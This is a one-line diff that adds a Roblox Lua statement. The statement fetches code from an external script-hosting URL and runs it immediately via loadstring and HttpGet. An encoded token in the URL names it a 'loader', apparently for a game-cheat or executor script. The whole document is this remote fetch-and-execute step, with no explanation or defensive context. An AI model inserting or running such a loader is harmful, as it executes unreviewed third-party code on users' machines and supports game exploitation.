@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.synscripts.org/run/eyJpZCI6IjVlMWZkMmE0LTMyYmQtNGE0ZC04ZGRiLTcwNjEzMDQ5MWQ0YyIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0="))()
